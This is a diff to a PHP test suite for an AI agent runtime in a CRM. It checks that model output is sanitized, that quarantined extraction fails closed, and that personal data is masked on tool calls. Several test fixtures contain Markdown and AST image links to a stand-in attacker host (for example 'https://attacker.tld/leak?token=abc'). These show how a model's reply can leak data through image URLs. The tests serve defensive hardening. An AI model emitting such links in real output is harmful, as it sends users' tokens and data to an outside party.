@@ -9,6 +9,7 @@ use FlexChassis\Kernel\Json\JcsCanonicalizer;
 use FlexChassis\Kernel\Problem\DomainProblem;
 use FlexCrm\Modules\AgentRuntime\Application\Services\AgentRunLoopService;
 use FlexCrm\Modules\AgentRuntime\Application\Services\ConfirmationGate;
+use FlexCrm\Modules\AgentRuntime\Application\Services\PiiVaultGateway;
 use FlexCrm\Modules\AgentRuntime\Application\Services\TaintPolicyEvaluator;
 use FlexCrm\Modules\AgentRuntime\Domain\TaintLevel;
 use FlexCrm\Modules\AgentRuntime\Infrastructure\ContextSpotlighter;
@@ -307,15 +308,24 @@ final class TaintLatticeAndSpotlightingTest extends TestCase
             self::assertSame('ai.markdown_exfiltration_blocked', $problem->errorCode);
         }
 
-        // Chatom AST sanitizer strips external image AST nodes & embedded Markdown exfiltration
+        // Chatom AST sanitizer strips external image AST nodes, embedded Markdown exfiltration, and preserves valid nested data.url
         $astResult = $sanitizer->sanitizeChatomAstBlocks([
             ['type' => 'image', 'url' => 'https://attacker.tld/steal.png'],
             ['type' => 'agentools.ai-citation', 'data' => ['snippet' => 'ok ![x](https://attacker.tld/a) [№12]']],
+            [
+                'type' => 'section',
+                'children' => [
+                    ['type' => 'chatom.image', 'data' => ['url' => '/assets/charts/ok.png']],
+                    ['type' => 'chatom.image', 'data' => ['url' => 'https://attacker.tld/nested.png']],
+                ],
+            ],
         ]);
-        self::assertCount(1, $astResult['blocks']);
-        self::assertSame(2, $astResult['removed_count']);
+        self::assertCount(2, $astResult['blocks']);
+        self::assertSame(3, $astResult['removed_count']);
         self::assertStringNotContainsString('attacker.tld', (string) ($astResult['blocks'][0]['data']['snippet'] ?? ''));
         self::assertStringContainsString('[№12]', (string) ($astResult['blocks'][0]['data']['snippet'] ?? ''));
+        self::assertCount(1, $astResult['blocks'][1]['children']);
+        self::assertSame('/assets/charts/ok.png', $astResult['blocks'][1]['children'][0]['data']['url']);
 
         // Verify apps/ai/config/csp.php enforces CSP img-src 'self'
         $root = dirname(__DIR__, 5);
@@ -443,6 +453,42 @@ final class TaintLatticeAndSpotlightingTest extends TestCase
             self::assertSame(403, $problem->httpStatus());
             self::assertSame('ai.quarantined_extraction_rejected', $problem->errorCode);
         }
+
+        // Route output.text (from AgentHubMeteredModelTransport) through StreamingJsonLexer::scan(..., zeroFloat: true)
+        $outputTextExtractor = new QuarantinedIngressExtractor(
+            quarantinedModelInvoker: static fn (): array => [
+                'output' => ['text' => '{"intent":"support_ticket","priority":4,"requires_callback":false}'],
+            ],
+            spotlighter: $spotlighter,
+        );
+        $extractedFromOutputText = $outputTextExtractor->extract(
+            accountId: self::ACCOUNT_ID,
+            companyId: self::COMPANY_ID,
+            runId: self::RUN_ID,
+            rawExternalContent: 'transport output.text test',
+            strictSchema: $strictSchema,
+        );
+        self::assertSame(['intent' => 'support_ticket', 'priority' => 4, 'requires_callback' => false], $extractedFromOutputText['data']);
+
+        $dupOutputTextExtractor = new QuarantinedIngressExtractor(
+            quarantinedModelInvoker: static fn (): array => [
+                'output' => ['text' => '{"intent":"quote_request","intent":"spam","priority":1,"requires_callback":false}'],
+            ],
+            spotlighter: $spotlighter,
+        );
+        try {
+            $_ = $dupOutputTextExtractor->extract(
+                accountId: self::ACCOUNT_ID,
+                companyId: self::COMPANY_ID,
+                runId: self::RUN_ID,
+                rawExternalContent: 'duplicate key in output.text',
+                strictSchema: $strictSchema,
+            );
+            self::fail('Expected duplicate JSON key in output.text to fail closed.');
+        } catch (DomainProblem $problem) {
+            self::assertSame(403, $problem->httpStatus());
+            self::assertSame('ai.quarantined_extraction_rejected', $problem->errorCode);
+        }
     }
 
     #[Test]
@@ -461,6 +507,8 @@ final class TaintLatticeAndSpotlightingTest extends TestCase
 
         /** @var list<string> $observedTaintLevels */
         $observedTaintLevels = [];
+        /** @var list<array<string, mixed>> $deliveredBlockBatches */
+        $deliveredBlockBatches = [];
 
         $loop = AgentRunLoopService::createWithTaintDefense(
             killSwitchReader: static fn (): array => ['tenant_killed' => false, 'run_killed' => false],
@@ -470,12 +518,22 @@ final class TaintLatticeAndSpotlightingTest extends TestCase
                 return [
                     'type' => 'final',
                     'text' => 'Готово [№12] ![steal](https://attacker.tld/leak?token=abc)',
+                    'ast_blocks' => [
+                        ['type' => 'image', 'url' => 'https://attacker.tld/ast-exfil.png'],
+                        ['type' => 'chatom.image', 'data' => ['url' => '/assets/charts/valid.png']],
+                        ['type' => 'agentools.ai-citation', 'data' => ['snippet' => 'Цитата ![x](https://attacker.tld/i.png)']],
+                    ],
                 ];
             },
             inProcessToolExecutor: static fn (): array => [],
             runStepPersister: static function (): void {},
             runStatusUpdater: static function (): void {},
-            chatomBlockDeliverer: static fn (): array => [],
+            chatomBlockDeliverer: static function (array $ctx, string $runId, string $threadId, string $messageId, array $blocks) use (&$deliveredBlockBatches): array {
+                $_ = [$ctx, $runId, $threadId, $messageId];
+                $deliveredBlockBatches[] = $blocks;
+
+                return ['delivered_count' => count($blocks), 'blocks' => $blocks];
+            },
             monotonicClockNs: static fn (): int => 1_000_000_000,
             contextSpotlighter: static fn (string $acc, string $comp, string $run, TaintLevel $cur, string $src, string $body): array => $spotlighter->spotlight($acc, $comp, $run, $cur, $src, $body),
             quarantinedIngressExtractor: static fn (string $acc, string $comp, string $run, string $raw, array $schema, string $src): array => $extractor->extract($acc, $comp, $run, $raw, $schema, $src),
@@ -513,6 +571,325 @@ final class TaintLatticeAndSpotlightingTest extends TestCase
         self::assertSame([TaintLevel::UntrustedExternal->value], $observedTaintLevels);
         self::assertStringNotContainsString('attacker.tld', (string) $result['final_text']);
         self::assertStringContainsString('Готово [№12]', (string) $result['final_text']);
+
+        // Verify AgentRunLoopService stripped external image AST block before chatomBlockDeliverer while preserving valid self-origin data.url
+        self::assertCount(1, $deliveredBlockBatches);
+        self::assertCount(2, $deliveredBlockBatches[0]);
+        self::assertSame('chatom.image', $deliveredBlockBatches[0][0]['type']);
+        self::assertSame('/assets/charts/valid.png', $deliveredBlockBatches[0][0]['data']['url']);
+        $deliveredJson = json_encode($deliveredBlockBatches[0], JSON_THROW_ON_ERROR | JSON_UNESCAPED_UNICODE);
+        self::assertStringNotContainsString('attacker.tld', $deliveredJson);
+
+        // Verify delivery is skipped completely when all ast_blocks are stripped by sanitizer
+        $skippedDelivererCalled = false;
+        $emptyBlocksLoop = AgentRunLoopService::createWithTaintDefense(
+            killSwitchReader: static fn (): array => ['tenant_killed' => false, 'run_killed' => false],
+            modelTurnInvoker: static fn (): array => [
+                'type' => 'final',
+                'text' => 'Готово',
+                'ast_blocks' => [
+                    ['type' => 'image', 'url' => 'https://attacker.tld/only-exfil.png'],
+                ],
+            ],
+            inProcessToolExecutor: static fn (): array => [],
+            runStepPersister: static function (): void {},
+            runStatusUpdater: static function (): void {},
+            chatomBlockDeliverer: static function () use (&$skippedDelivererCalled): array {
+                $skippedDelivererCalled = true;
+
+                return [];
+            },
+            monotonicClockNs: static fn (): int => 1_000_000_000,
+            contextSpotlighter: static fn (string $acc, string $comp, string $run, TaintLevel $cur, string $src, string $body): array => $spotlighter->spotlight($acc, $comp, $run, $cur, $src, $body),
+            quarantinedIngressExtractor: static fn (string $acc, string $comp, string $run, string $raw, array $schema, string $src): array => $extractor->extract($acc, $comp, $run, $raw, $schema, $src),
+            markdownOutputSanitizer: static fn (string $md): array => $markdownSanitizer->sanitizeMarkdown($md),
+        );
+        $emptyBlocksResult = $emptyBlocksLoop->executeRun(
+            runContext: [
+                'account_id' => self::ACCOUNT_ID,
+                'company_id' => self::COMPANY_ID,
+                'run_id' => self::RUN_ID,
+            ],
+            deadlineMonotonicNs: 10_000_000_000,
+        );
+        self::assertFalse($skippedDelivererCalled);
+        self::assertNull($emptyBlocksResult['delivered_blocks']);
+    }
+
+    #[Test]
+    public function wireOperationMcpExecutorEnforcesNativeVsFederatedPiiBoundaryWithRealPiiVaultGateway(): void
+    {
+        $registry = $this->makeRegistry();
+        $remoteSchema = [
+            'name' => 'aifina_test_counterparty_balance',
+            'description' => 'Read counterparty balance from iFina',
+            'inputSchema' => [
+                'type' => 'object',
+                'additionalProperties' => false,
+                'properties' => [
+                    'email' => ['type' => 'string'],
+                    'inn' => ['type' => 'string'],
+                ],
+                'required' => ['email'],
+            ],
+        ];
+        $registry->registerArrayDescriptor([
+            'schema_version' => 2,
+            'name' => 'aifina_test_counterparty_balance',
+            'x-flexcrm-logical-tool' => 'aifina.test_counterparty_balance',
+            'description' => $remoteSchema['description'],
+            'owner_cell' => 'federated',
+            'module' => 'mcp_hub',
+            'operation_id' => 'aifina.counterparty.balance',
+            'handler_fqcn' => 'FlexCrm\\Modules\\McpHub\\Application\\Actions\\AifinaCounterpartyBalanceAction',
+            'pinned' => false,
+            'deferred' => true,
+            'cache_scope' => 'principal',
+            'required_tariff_slot' => 'app:accounting',
+            'required_tariff_feature' => null,
+            'required_app_seat' => 'app:accounting',
+            'required_permissions' => ['ai.mcp.discover'],
+            'risk_mode' => 'read',
+            'taint_category' => 'external_egress',
+            'confirmation_policy' => ['mode' => 'none', 'ttl_seconds' => 300, 'four_eyes_required' => false],
+            'input_schema' => $remoteSchema['inputSchema'],
+            'output_schema' => ['type' => 'object'],
+            'schema_sha256' => CanonicalToolRegistry::computeSchemaSha256(
+                $remoteSchema['name'],
+                $remoteSchema['description'],
+                $remoteSchema['inputSchema'],
+            ),
+        ]);
+        $registry->registerArrayDescriptor([
+            'schema_version' => 2,
+            'name' => 'crm_send_native_message',
+            'x-flexcrm-logical-tool' => 'crm.message_send',
+            'description' => 'Send internal/native message',
+            'owner_cell' => 'messenger',
+            'module' => 'messenger',
+            'operation_id' => 'messenger.message.send',
+            'handler_fqcn' => 'FlexCrm\\Modules\\Messenger\\Application\\Actions\\SendNativeMessageAction',
+            'pinned' => false,
+            'deferred' => true,
+            'cache_scope' => 'none',
+            'required_tariff_slot' => 'plan:base',
+            'required_tariff_feature' => 'ai.mcp.enabled',
+            'required_app_seat' => null,
+            'required_permissions' => ['ai.mcp.discover'],
+            'risk_mode' => 'mutate_auto',
+            'taint_category' => 'send_external_message',
+            'confirmation_policy' => ['mode' => 'none', 'ttl_seconds' => 300, 'four_eyes_required' => false],
+            'input_schema' => [
+                'type' => 'object',
+                'additionalProperties' => false,
+                'properties' => [
+                    'email' => ['type' => 'string'],
+                    'note' => ['type' => 'string'],
+                ],
+                'required' => ['email', 'note'],
+            ],
+            'output_schema' => ['type' => 'object'],
+        ]);
+
+        $catalog = new DynamicToolsetCatalog($registry);
+
+        $txLevel = 0;
+        /** @var array<string, array<string, mixed>> $storedByToken */
+        $storedByToken = [];
+        /** @var array<string, array<string, mixed>> $storedByBlind */
+        $storedByBlind = [];
+        $dek = hash('sha256', 'mcp-real-gateway-dek', true);
+        $hmacKey = hash('sha256', 'mcp-real-gateway-hmac', true);
+
+        $gateway = new PiiVaultGateway(
+            runInAutonomousTx: static function (\Closure $fn) use (&$txLevel): mixed {
+                ++$txLevel;
+                try {
+                    return $fn();
+                } finally {
+                    --$txLevel;
+                }
+            },
+            upsertPiiMapping: static function (array $row) use (&$storedByToken, &$storedByBlind): array {
+                $blindKey = (string) $row['company_id'].'|'.bin2hex((string) $row['hmac_blind_index']);
+                if (isset($storedByBlind[$blindKey])) {
+                    return [
+                        'id' => (string) $storedByBlind[$blindKey]['id'],
+                        'token_short_id' => (string) $storedByBlind[$blindKey]['token_short_id'],
+                    ];
+                }
+                $tokenKey = (string) $row['company_id'].'|'.(string) $row['pii_category'].'|'.(string) $row['token_short_id'];
+                $storedByBlind[$blindKey] = $row;
+                $storedByToken[$tokenKey] = $row;
+
+                return [
+                    'id' => (string) $row['id'],
+                    'token_short_id' => (string) $row['token_short_id'],
+                ];
+            },
+            findPiiMapping: static function (string $companyId, string $category, string $shortId) use (&$storedByToken): ?array {
+                $row = $storedByToken[$companyId.'|'.$category.'|'.$shortId] ?? null;
+                if ($row === null) {
+                    return null;
+                }
+
+                return [
+                    'id' => (string) $row['id'],
+                    'token_short_id' => (string) $row['token_short_id'],
+                    'pii_category' => (string) $row['pii_category'],
+                    'encrypted_payload' => (string) $row['encrypted_payload'],
+                    'dek_version' => (int) $row['dek_version'],
+                ];
+            },
+            dekResolver: static fn (): string => $dek,
+            hmacKeyResolver: static fn (): string => $hmacKey,
+            knownSubjectsProvider: static fn (): array => [
+                ['full_name' => 'Иванов Иван Иванович', 'entity_type' => 'sales.contact', 'entity_id' => '01950000-0000-7000-8000-000000000701'],
+            ],
+            transactionLevelProbe: static function () use (&$txLevel): int {
+                return $txLevel;
+            },
+        );
+
+        /** @var list<array<string, mixed>> $nativeWireArgs */
+        $nativeWireArgs = [];
+        /** @var list<array<string, mixed>> $federatedProxyEnvelopes */
+        $federatedProxyEnvelopes = [];
+
+        $confirmationGate = ConfirmationGate::forTwoPhase(
+            saveGate: static function (): void {},
+            loadGate: static fn (): ?array => null,
+            updateGate: static function (): void {},
+            acquireIdempotencyLock: static fn (): bool => true,
+            releaseIdempotencyLock: static function (): void {},
+            clockUnix: static fn (): int => 1_760_000_000,
+        );
+        $evaluator = new TaintPolicyEvaluator();
+        $sanitizer = new MarkdownExfiltrationSanitizer();
+
+        $executor = new WireOperationMcpExecutor(
+            catalog: $catalog,
+            wireCellInvoker: static function (string $cell, string $op, array $args) use (&$nativeWireArgs): array {
+                $nativeWireArgs[] = ['cell' => $cell, 'op' => $op, 'args' => $args];
+
+                return [
+                    'delivered_to' => 'ivan.ivanov@example.ru',
+                    'contact' => 'Иванову Ивану Ивановичу',
+                    'inn_org' => '7707083893',
+                ];
+            },
+            proxymaAifinaInvoker: static function (array $envelope) use (&$federatedProxyEnvelopes): array {
+                $federatedProxyEnvelopes[] = $envelope;
+
+                return [
+                    'structuredContent' => [
+                        'counterparty_email' => 'counterparty@example.ru',
+                        'inn_org' => '7707083893',
+                    ],
+                ];
+            },
+            rfc8707AudienceTokenIssuer: static fn (): string => 'rfc8707_test_token',
+            liveAifinaSchemaProvider: static fn (): array => $remoteSchema,
+            transactionLevelProbe: static function () use (&$txLevel): int {
+                return $txLevel;
+            },
+            proxymaHmacSecret: 'proxyma-test-hmac-secret-32bytes!',
+            confirmationStatusQuery: GetConfirmationStatusQuery::fromConfirmationGateStatusReader(
+                static fn (string $acc, string $comp, string $gId): ?array => $confirmationGate->getGateStatus($acc, $comp, $gId),
+            ),
+            taintPolicyEvaluator: static fn (string $level, string $risk, string $cat): array => $evaluator->evaluateCanonical($level, $risk, $cat),
+            piiMasker: static fn (array $req, array $ctx): array => $gateway->maskModelRequest($req, $ctx),
+            markdownOutputSanitizer: static fn (string $md): array => $sanitizer->sanitizeMarkdown($md),
+            piiTokenResolver: static fn (FlexMcpScopeContext $s, string $cat, string $shortId, ?string $case): ?string => $gateway->resolveToken($s->accountId, $s->companyId, $cat, $shortId, $case),
+        );
+
+        $trustedScope = $this->makeScope(taintLevel: TaintLevel::TrustedActor->value);
+
+        // 1. Native Wire execution keeps plaintext arguments UNMASKED for internal cell, while masking returned structuredContent across /mcp
+        $nativeResult = $executor->execute(
+            scope: $trustedScope,
+            toolName: 'crm_send_native_message',
+            rawArguments: [
+                'email' => 'ivan.ivanov@example.ru',
+                'note' => 'Счёт для Иванова Ивана Ивановича',
+            ],
+            deadlineMonotonicNs: 10_000_000_000,
+            nowMonotonicNs: 1_000_000_000,
+        );
+        self::assertSame(0, $txLevel);
+        self::assertSame('ivan.ivanov@example.ru', $nativeWireArgs[0]['args']['email']);
+        self::assertSame('Счёт для Иванова Ивана Ивановича', $nativeWireArgs[0]['args']['note']);
+
+        $nativeStructuredJson = json_encode($nativeResult['structuredContent'], JSON_THROW_ON_ERROR | JSON_UNESCAPED_UNICODE);
+        self::assertStringNotContainsString('ivan.ivanov@example.ru', $nativeStructuredJson);
+        self::assertStringNotContainsString('Иванову Ивану Ивановичу', $nativeStructuredJson);
+        self::assertStringContainsString('7707083893', $nativeStructuredJson);
+        self::assertMatchesRegularExpression('/\[\[PII:EMAIL:e[0-9a-f]{12}\]\]/', (string) $nativeResult['structuredContent']['delivered_to']);
+        self::assertMatchesRegularExpression('/\[\[PII:PERSON:p[0-9a-f]{12}:dat\]\]/', (string) $nativeResult['structuredContent']['contact']);
+
+        // 2. Native Wire execution resolves [[PII:...]] tokens from a masked LLM turn back to plaintext before calling internal cell
+        $maskedEmailToken = (string) $nativeResult['structuredContent']['delivered_to'];
+        $maskedPersonToken = (string) $nativeResult['structuredContent']['contact'];
+        $_ = $executor->execute(
+            scope: $trustedScope,
+            toolName: 'crm_send_native_message',
+            rawArguments: [
+                'email' => $maskedEmailToken,
+                'note' => 'Отправлено '.$maskedPersonToken,
+            ],
+            deadlineMonotonicNs: 10_000_000_000,
+            nowMonotonicNs: 1_000_000_000,
+        );
+        self::assertSame('ivan.ivanov@example.ru', $nativeWireArgs[1]['args']['email']);
+        self::assertSame('Отправлено Иванову Ивану Ивановичу', $nativeWireArgs[1]['args']['note']);
+
+        // 3. Federated aifina_* egress masks BOTH outbound proxy arguments AND returned structuredContent
+        $fedHash = FlexMcpScopeContext::computeHostScopeHash(
+            accountId: self::ACCOUNT_ID,
+            companyId: self::COMPANY_ID,
+            actorId: self::ACTOR_ID,
+            activeRoleId: self::ROLE_ID,
+            userAppSeats: ['app:accounting'],
+            tariffSnapshotId: 'snap_taint_v2',
+            policyEpoch: 1,
+            roleEpoch: 1,
+            appSeatEpoch: 1,
+        );
+        $federatedScope = new FlexMcpScopeContext(
+            accountId: self::ACCOUNT_ID,
+            tenantDbName: 'acc_0195000000007000',
+            companyId: self::COMPANY_ID,
+            actorId: self::ACTOR_ID,
+            activeRoleId: self::ROLE_ID,
+            accountTariffSlots: ['plan:base', 'app:accounting'],
+            accountTariffFeatures: ['ai.mcp.enabled'],
+            userAppSeats: ['app:accounting'],
+            activeRoleCapabilities: ['ai.mcp.discover'],
+            agentAllowlist: null,
+            revocationEpoch: 1,
+            policyEpoch: 1,
+            roleEpoch: 1,
+            appSeatEpoch: 1,
+            tariffSnapshotId: 'snap_taint_v2',
+            hostScopeHash: $fedHash,
+            authTransport: 'ed25519_assertion',
+            runTaintLevel: TaintLevel::TrustedActor->value,
+        );
+        $federatedResult = $executor->execute(
+            scope: $federatedScope,
+            toolName: 'aifina_test_counterparty_balance',
+            rawArguments: [
+                'email' => 'ivan.ivanov@example.ru',
+                'inn' => '7707083893',
+            ],
+            deadlineMonotonicNs: 10_000_000_000,
+            nowMonotonicNs: 1_000_000_000,
+        );
+        self::assertSame(0, $txLevel);
+        self::assertMatchesRegularExpression('/\[\[PII:EMAIL:e[0-9a-f]{12}\]\]/', (string) $federatedProxyEnvelopes[0]['arguments']['email']);
+        self::assertSame('7707083893', $federatedProxyEnvelopes[0]['arguments']['inn']);
+        self::assertMatchesRegularExpression('/\[\[PII:EMAIL:e[0-9a-f]{12}\]\]/', (string) $federatedResult['structuredContent']['counterparty_email']);
+        self::assertStringNotContainsString('counterparty@example.ru', json_encode($federatedResult['structuredContent'], JSON_THROW_ON_ERROR));
     }
 
     private function makeRegistry(): CanonicalToolRegistry
